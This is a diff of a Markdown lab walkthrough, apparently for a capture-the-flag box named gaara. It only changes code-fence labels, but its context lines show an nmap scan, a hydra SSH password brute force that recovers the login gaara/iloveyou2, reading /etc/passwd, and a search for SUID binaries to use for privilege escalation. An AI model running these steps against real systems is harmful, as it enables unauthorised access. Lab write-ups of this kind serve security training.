@@ -31,7 +31,7 @@ nmap -sVC -p22,80 $TARGET -oN service
 ```
 
 **Output**
-```
+```text
 
 PORT   STATE SERVICE VERSION
 22/tcp open  ssh     OpenSSH 7.9p1 Debian 10+deb10u2 (protocol 2.0)
@@ -62,7 +62,7 @@ nikto -h http://$TARGET
 hydra -l gaara -P /usr/share/wordlists/rockyou.txt ssh://$TARGET -t 4 -V
 ```
 **Output**
-```
+```text
 [ATTEMPT] target 192.168.228.142 - login "gaara" - pass "iloveyou2" - 206 of 14344399 [child 3] (0/0)
 [22][ssh] host: 192.168.228.142   login: gaara   password: iloveyou2
 ```
@@ -79,7 +79,7 @@ cat /etc/passwd
 find / -perm -4000 -type f 2>/dev/null | xargs ls -la | grep -v snap
 ```
 **Output**
-```
+```text
 /usr/bin/gdb
 /usr/bin/sudo
 /usr/bin/gimp-2.10
